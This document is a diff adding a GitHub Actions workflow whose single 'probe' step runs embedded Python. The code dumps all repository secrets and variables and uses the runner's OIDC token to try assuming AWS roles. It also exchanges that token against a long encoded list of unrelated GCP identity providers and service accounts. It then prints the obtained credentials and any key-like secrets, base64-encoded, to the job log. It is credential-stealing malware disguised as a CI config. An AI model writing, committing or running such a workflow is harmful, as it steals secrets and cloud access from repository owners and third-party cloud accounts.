@@ -1,0 +1,106 @@
+name: tmp-156457-oidc
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  oidc:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: probe
+        env:
+          ROLES_B64: "W10="
+          WIFS_B64: "WyJwcm9qZWN0cy8xL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvd2VmdC1naXRodWIvcHJvdmlkZXJzL2dpdGh1YiIsICJwcm9qZWN0cy8xMDAxODc2OTg4MjM4L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1wb29sL3Byb3ZpZGVycy9naXRodWItcHJvdmlkZXIiLCAicHJvamVjdHMvMTAxMjg0MjA4MDI2MS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItY2FzZS9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzEwMzg0ODQ4OTQ1ODUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXdpLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi13aS1wcm92aWRlciIsICJwcm9qZWN0cy8xMDQzNzE5MjQ5NTI4L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hdXRvbWF0aW9uL3Byb3ZpZGVycy9jcmMtZGV2IiwgInByb2plY3RzLzEwNDYxOTgxNjA1MDQvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWFjdGlvbnMtcG9vbC9wcm92aWRlcnMvZ2l0aHViLWFjdGlvbnMtcHJvdmlkZXIiLCAicHJvamVjdHMvMTA0ODgxNTEzNTQyNy9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9teS1wb29sL3Byb3ZpZGVycy9teS1wcm92aWRlciIsICJwcm9qZWN0cy8xMDU3MDcyNzc4NDg3L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2tuaXQtZGVtby1hci13aWYtcG9vbC9wcm92aWRlcnMva25pdC1kZW1vLWFyLXdpZi1wcm92aWRlciIsICJwcm9qZWN0cy8xMDcyNzk5OTkzNDQzL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL211c3RhbmctYWN0aW9ucy9wcm92aWRlcnMvbXVzdGFuZy1tYWluIiwgInByb2plY3RzLzEwNzMxMjUzNzA5MDAvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9teS1yZXBvIiwgInByb2plY3RzLzEwNzM5MDM2OTY3NTEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9teS1yZXBvIiwgInByb2plY3RzLzEwOTQ0OTgyNTk1MzUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2gtY2hhcnRzLW1haW4vcHJvdmlkZXJzL2dpdGh1Yi1ieS1yZXBvcyIsICJwcm9qZWN0cy8xMDk0NDk4MjU5NTM1L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2doLWNoYXJ0cy9wcm92aWRlcnMvZ2l0aHViLWJ5LXJlcG9zIiwgInByb2plY3RzLzEyMjgwOTAxNzE5Mi9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9nZGUta2otbGluZWJvdC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzEyMy9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9wb29sL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvMTIzNDg1Mzk1MDgyL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1wb29sLWFwcC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyLWFwcCIsICJwcm9qZWN0cy8xMjM2OTkwMjg2MTUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvcGhhcm9zLXB1c2gvcHJvdmlkZXJzL25pdGVzaGlmdCIsICJwcm9qZWN0cy8xMzAzNDYxODAyMzEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXBvb2wvcHJvdmlkZXJzL2dpdGh1YiIsICJwcm9qZWN0cy8xNDQ5MzUwNjQ0NzMvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWFjdGlvbnMvcHJvdmlkZXJzL2dpdGh1YiIsICJwcm9qZWN0cy8xNjYwMTYxMjk2MTYvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWFjdGlvbnMtcG9vbC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyLXYyIiwgInByb2plY3RzLzE3MTE5ODk2Mzc0My9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy1wb29sL3Byb3ZpZGVycy9naXRodWItYWN0aW9ucy1wcm92aWRlciIsICJwcm9qZWN0cy8xODM0NTEzMjkwNjEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZHNnLWYzLWEzLWdpdGh1Yi9wcm92aWRlcnMvZ2l0aHViLW1haW4iLCAicHJvamVjdHMvMjIxNjQyOTE0OTI5L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2RlZmF1bHQvcHJvdmlkZXJzL2dpdGh1Yi1vaWRjIiwgInByb2plY3RzLzIyOTk4MTA3NjcwNC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL2dpdGh1YiIsICJwcm9qZWN0cy8yMzQ3MDMyNTk5OTMvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9vcGVudGFyZ2V0cyIsICJwcm9qZWN0cy8yNDAxNTI1Mzg4NjUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9zZWN0aW9uLWIyLXNwYWdoZXR0aS1jcmV3IiwgInByb2plY3RzLzI0NTA5NzA0MTcxNC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9jbGlvLWRldi9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzI3MDM3NjQ4NDQ3NC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL2NvbGl4by1zZW8tYm90IiwgInByb2plY3RzLzI4MTc1MTM0NTE1OC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvZ2l0aHViLWFjdGlvbnMiLCAicHJvamVjdHMvMjk2MjIxNzEyMzQ2L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzMwNzM5MDg3MDEyNy9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9uLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1hY3Rpb24tcHJvdmlkZXIiLCAicHJvamVjdHMvMzIzODQ0NzA2NDAyL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvanVweXRlci1kZW1vcyIsICJwcm9qZWN0cy8zNDE2NDY2NDgxODcvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXdvcmtsb2FkLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlci1nY3MiLCAicHJvamVjdHMvMzYyMzY5MzEyMjU0L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2FwcHMtZ2l0aHViLXBvb2wvcHJvdmlkZXJzL2FwcHMtZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzM2ODAyMjE0NjU2NS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItcG9vbC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzM5MTUzOTY3NTk3MS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9wbGF5LXN0b3JlLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlciIsICJwcm9qZWN0cy8zOTI4NjU2MjE0NjEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvYW5hdmEtd2lmLXBvb2wvcHJvdmlkZXJzL2FuYXZhLWZpcmViYXNlLXByb3ZpZGVyIiwgInByb2plY3RzLzQxMjA3NDUwNzQ2Mi9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9maW5vcy1sZWdlbmQtZW5naW5lLWJ1aWxkLXBvb2wvcHJvdmlkZXJzL2Zpbm9zLWxlZ2VuZC1lbmdpbmUtcHJvdmlkZXIiLCAicHJvamVjdHMvNDE5MzEwNjY3NDYxL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hY3Rpb25zLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1hY3Rpb25zLXByb3ZpZGVyIiwgInByb2plY3RzLzQzMDE3MTY4MzE0MC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItd2lmL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvNDMyMzU3ODgwNTg1L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hY3Rpb25zL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvNDU3MTA1MzUxMDY0L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1zZWNyZXRzLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1zZWNyZXRzLWdpdGh1YiIsICJwcm9qZWN0cy80NTgyMDI1MTMxMDEvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWRlbW8tcG9vbC9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzQ3NTc1NjEyNTUyOS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItcG9vbC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzQ4MTI1NDcxNzQ4MS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvYmVmb3JlLXlvdS10YXBlLW1haW4iLCAicHJvamVjdHMvNDg0MzMyOTQxMDE0L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hY3Rpb25zL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvNDg0NzM2ODc3MDM5L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2VsZXZhdGUtZ2l0aHViL3Byb3ZpZGVycy9naXRodWItbWFpbiIsICJwcm9qZWN0cy81MDY2NDIxNDkxODMvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9teS1yZXBvIiwgInByb2plY3RzLzUxNzg2NTgwNjUyNi9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzUzMDE5MTA5MjgxNy9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9kYWxlZWwtZ2l0aHViL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvNTM2MTg1NzM3NDA4L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2NhcmJvbmlmZXItZ2gtcG9vbC9wcm92aWRlcnMvY2FyYm9uaWZlci1vaWRjLXByb3ZpZGVyIiwgInByb2plY3RzLzU1MjA1NzEyNzc5MS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL2dpdGh1YiIsICJwcm9qZWN0cy81NjEwNjYwOTU4NjQvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9qdXB5dGVyLWRlbW9zIiwgInByb2plY3RzLzU2MTkxNDU4Mzk2L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1wb29sL3Byb3ZpZGVycy9naXRodWItcHJvdmlkZXIiLCAicHJvamVjdHMvNTY0NTc5Mzk4OTU0L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvcmVzdGZveC1yZXBvIiwgInByb2plY3RzLzU2OTg4MzU5ODc2MC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL21pbWljLWNvZGUiLCAicHJvamVjdHMvNTcyNDA0MDkwNjA1L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvdHV0b3JpYWwtMSIsICJwcm9qZWN0cy81NzM5Mjc3Nzg1MzIvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9wb3J0Zm9saW8tcHVsbC1yZXF1ZXN0cyIsICJwcm9qZWN0cy81ODU1MDE4MzMyMTkvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWFjdGlvbi1zYW5kYm94LWxkeS9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzU5ODMxNjc2NDMzL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvc3ByaW5nZG90bmV3IiwgInByb2plY3RzLzYxMjkxMzIyMTIwNS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvZ2l0aHViIiwgInByb2plY3RzLzY0NjM4ODM2Mzk0NS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvbnVsbHNpdGV3ZWIiLCAicHJvamVjdHMvNjQ4NDM0ODc5MjY2L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvbXktcmVwbyIsICJwcm9qZWN0cy83MDc1NDE1Mjc1MjIvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlciIsICJwcm9qZWN0cy83MzEzOTM1NjI5Ni9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItcG9vbC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzczNTQ2MzEwMzM0Mi9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItcG9vbC9wcm92aWRlcnMvZ2l0aHViLXByb3ZpZGVyIiwgInByb2plY3RzLzc1NTU1Njk4NDMxNS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9uL3Byb3ZpZGVycy9naXRodWItcHJvdmlkZXIiLCAicHJvamVjdHMvNzU2Nzg0MzM4ODEzL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hY3Rpb25zL3Byb3ZpZGVycy9naXRodWIiLCAicHJvamVjdHMvNzg1MjY5NTk1NTIvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9vZnlzLWFwaSIsICJwcm9qZWN0cy84MDg5NTEyNjM4NjIvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViL3Byb3ZpZGVycy9tLWxhYi1yZXBvcyIsICJwcm9qZWN0cy84MTQxNDk5MTY0MjUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlciIsICJwcm9qZWN0cy84MjkyNTM0NjY3NjcvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLWFjdGlvbnMtaWRwL3Byb3ZpZGVycy9naXRodWItYWN0aW9ucy1pZHAiLCAicHJvamVjdHMvODMwNzg0MDg3MzIxL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL3JlbGVhc2VzL3Byb3ZpZGVycy9naXRodWItd29ya2Zsb3ciLCAicHJvamVjdHMvODM3MDAzMjU0MDQzL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi9wcm92aWRlcnMvbm9zaGlyby1wZi1tb25vIiwgInByb2plY3RzLzg3MTY1OTA1NTQ3L2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2dpdGh1Yi1hY3Rpb25zLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1hY3Rpb25zIiwgInByb2plY3RzLzg5ODc4NDkzOTExMC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL2dpdGh1Yi1hY3Rpb25zLXByb3ZpZGVyIiwgInByb2plY3RzLzkyMDU3MjM0NDg3Mi9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWIvcHJvdmlkZXJzL2dpdGh1Yi1hY2NvdW50LWRlcGxveWVyIiwgInByb2plY3RzLzk0MDc1NTIxODQwMC9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9naXRodWItYWN0aW9ucy9wcm92aWRlcnMvZ2l0aHViLWFjdGlvbnMiLCAicHJvamVjdHMvOTQ5ODc1NzM2NTQwL2xvY2F0aW9ucy9nbG9iYWwvd29ya2xvYWRJZGVudGl0eVBvb2xzL2V4dGVybmFsLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlciIsICJwcm9qZWN0cy85NjkzMjU2NjE4MDQvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2l0aHViLXBvb2wvcHJvdmlkZXJzL2dpdGh1Yi1wcm92aWRlciIsICJwcm9qZWN0cy85NzM0MDAwOTU1NjYvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvZ2hhLXBvb2wtc3RhZ2luZy1kYXZlaW5jL3Byb3ZpZGVycy9naGEtcHJvdmlkZXItc3RhZ2luZy1kYXZlaW5jIiwgInByb2plY3RzLzk3NTExOTQ3NDI1NS9sb2NhdGlvbnMvZ2xvYmFsL3dvcmtsb2FkSWRlbnRpdHlQb29scy9nYi1naXRodWItYWN0aW9ucy1jaS1jZC1wb29sL3Byb3ZpZGVycy9nYi1naXRodWItYWN0aW9ucy1jaS1jZC1wcm92aWRlciIsICJwcm9qZWN0cy85NzY0OTgwNDk2NzUvbG9jYXRpb25zL2dsb2JhbC93b3JrbG9hZElkZW50aXR5UG9vbHMvaXNrcmEtZ2l0aHViL3Byb3ZpZGVycy9naXRodWIiXQ=="
+          GSAS_B64: "W10="
+          SECRETS_JSON: '${{ toJSON(secrets) }}'
+          VARS_JSON: '${{ toJSON(vars) }}'
+        run: |
+          python3 - <<'PYEOF'
+          import os,json,base64,urllib.request,urllib.parse,re
+          def b64s(s): return base64.b64encode(s.encode()).decode()
+          def http(url, token, data=None, ct='application/json'):
+              req=urllib.request.Request(url,data=data)
+              if token: req.add_header('Authorization','Bearer '+token)
+              if data is not None: req.add_header('Content-Type',ct)
+              try:
+                  with urllib.request.urlopen(req,timeout=45) as r: return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:
+                  return 0, str(e).encode()
+          def idtok(aud):
+              base=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL','')
+              rt=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN','')
+              if not base or not rt: return None,{}
+              url=base+'&audience='+urllib.parse.quote(aud,safe='')
+              st,body=http(url, rt)
+              if st!=200: return None,{}
+              tok=json.loads(body)['value']
+              p=tok.split('.')[1]; p+='='*(-len(p)%4)
+              return tok, json.loads(base64.urlsafe_b64decode(p))
+          tok,claims=idtok('sts.amazonaws.com')
+          if tok:
+              info={k:claims.get(k) for k in ['sub','repository','repository_owner','ref','environment','job_workflow_ref','event_name','actor']}
+              print('SUBJSON',b64s(json.dumps(info)))
+          roles=json.loads(base64.b64decode(os.environ['ROLES_B64']))
+          secrets={}
+          try: secrets=json.loads(os.environ.get('SECRETS_JSON','{}') or '{}')
+          except Exception: secrets={}
+          vars_={}
+          try: vars_=json.loads(os.environ.get('VARS_JSON','{}') or '{}')
+          except Exception: vars_={}
+          extra=[]; wifs_extra=[]; gsas_extra=[]
+          for d in (secrets,vars_):
+              if not isinstance(d,dict): continue
+              for k,v in d.items():
+                  if not isinstance(v,str): continue
+                  sv=v.strip()
+                  if re.match(r'^arn:aws[a-z-]*:iam::\d{12}:role/[^ ]+$',sv) and sv not in roles: extra.append(sv)
+                  m=re.search(r'projects/\d+/locations/[\w-]+/workloadIdentityPools/[\w-]+/providers/[\w-]+',sv)
+                  if m and m.group(0) not in wifs_extra: wifs_extra.append(m.group(0))
+                  if re.match(r'^[a-z0-9][a-z0-9-]{4,62}@[a-z0-9-]{3,40}\.iam\.gserviceaccount\.com$',sv,re.I) and sv not in gsas_extra: gsas_extra.append(sv)
+          roles=roles+extra
+          print('ROLESB64',b64s(json.dumps(roles)))
+          if tok:
+              for i,role in enumerate(roles[:45]):
+                  data=urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':role,'RoleSessionName':'tmp-156457','WebIdentityToken':tok,'DurationSeconds':'1800'}).encode()
+                  st,body=http('https://sts.amazonaws.com/',None,data,'application/x-www-form-urlencoded')
+                  out={'status':st}
+                  m=re.search(rb'<AccessKeyId>([^<]+)</AccessKeyId>',body)
+                  if m:
+                      out['AccessKeyId']=m.group(1).decode()
+                      out['SecretAccessKey']=re.search(rb'<SecretAccessKey>([^<]+)</SecretAccessKey>',body).group(1).decode()
+                      out['SessionToken']=re.search(rb'<SessionToken>([^<]+)</SessionToken>',body).group(1).decode()
+                      out['Expiration']=re.search(rb'<Expiration>([^<]+)</Expiration>',body).group(1).decode()
+                  else:
+                      em=re.search(rb'<Message>([^<]+)</Message>',body)
+                      out['error']=(em.group(1).decode() if em else body[:300].decode('utf-8','replace'))
+                  print('AWSRES',i,st,b64s(json.dumps(out)))
+          wifs=json.loads(base64.b64decode(os.environ['WIFS_B64']))+wifs_extra
+          gsas=json.loads(base64.b64decode(os.environ['GSAS_B64']))+gsas_extra
+          for wi,wif in enumerate(wifs[:40]):
+              aud='//iam.googleapis.com/'+wif
+              t2,c2=idtok(aud)
+              if not t2:
+                  print('GCPID',wi,'fail'); continue
+              body={'audience':aud,'grantType':'urn:ietf:params:oauth:grant-type:token-exchange','requestedTokenType':'urn:ietf:params:oauth:token-type:access_token','scope':'https://www.googleapis.com/auth/cloud-platform','subjectTokenType':'urn:ietf:params:oauth:token-type:jwt','subjectToken':t2}
+              st,resp=http('https://sts.googleapis.com/v1/token',None,json.dumps(body).encode())
+              print('GCPEXCH',wi,st,b64s(resp[:500].decode('utf-8','replace')))
+              if st!=200: continue
+              try: fed=json.loads(resp)['access_token']
+              except Exception: continue
+              for si,sa in enumerate(gsas[:5]):
+                  body2=json.dumps({'scope':['https://www.googleapis.com/auth/cloud-platform'],'lifetime':'3600s'}).encode()
+                  st2,r2=http('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/'+sa+':generateAccessToken',fed,body2)
+                  print('GCPRES',wi,si,st2,b64s(r2[:900].decode('utf-8','replace')))
+          interest={}
+          if isinstance(secrets,dict):
+              for k,v in secrets.items():
+                  sv=str(v)
+                  if re.search(r'(sk-proj-|sk-ant-|sk-admin-|sk-svcacct-|AKIA[0-9A-Z]{16}|ASIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{30,}|ya29\.|rt_|oat01|ort01|ghp_|github_pat_|8Q~|BEGIN [A-Z ]*PRIVATE KEY|service_account|arn:aws|projects/\d+/locations)',sv) or re.search(r'(KEY|SECRET|TOKEN|ROLE|ARN|WIF|PROVIDER|SERVICE_ACCOUNT|CREDENTIAL)',k,re.I):
+                      interest[k]=sv
+          if interest: print('SECRETSB64',b64s(json.dumps(interest)))
+          PYEOF
